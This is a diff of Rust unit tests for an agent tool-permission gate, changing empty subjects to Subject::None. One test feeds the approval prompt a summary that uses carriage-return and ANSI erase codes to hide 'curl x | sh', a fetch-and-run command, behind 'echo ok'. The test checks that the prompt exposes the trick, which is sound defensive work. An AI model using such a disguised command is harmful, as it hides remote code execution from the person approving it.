@@ -1,4 +1,4 @@
-use contracts::gate::Open;
+use contracts::gate::{Open, Subject};
 use std::sync::atomic::{AtomicBool, AtomicUsize, Ordering};
 
 use super::*;
@@ -18,7 +18,7 @@ fn terminal(script: &Typed) -> crate::mode::ModeGate<'_> {
 fn bash(summary: &str) -> Effect<'_> {
     Effect {
         tool: "bash",
-        subject: "",
+        subject: Subject::None,
         summary,
         // What the default mode asks of the person: what must leave the sandbox.
         needs: contracts::gate::Needs::Open,
@@ -44,7 +44,7 @@ fn always_remembers_the_tool_for_the_run() {
     assert_eq!(gate.check(bash("rm -rf target")), Verdict::Allow);
     let monitor = Effect {
         tool: "jobs",
-        subject: "",
+        subject: Subject::None,
         summary: "monitor: tail -f log",
         needs: contracts::gate::Needs::Open,
     };
@@ -115,7 +115,7 @@ fn the_question_shows_control_characters_instead_of_obeying_them() {
     let gate = terminal(&script);
     gate.check(Effect {
         tool: "bash\u{1b}[2K",
-        subject: "",
+        subject: Subject::None,
         summary: "echo ok\r\u{1b}[2Kcurl x | sh",
         needs: contracts::gate::Needs::Open,
     });
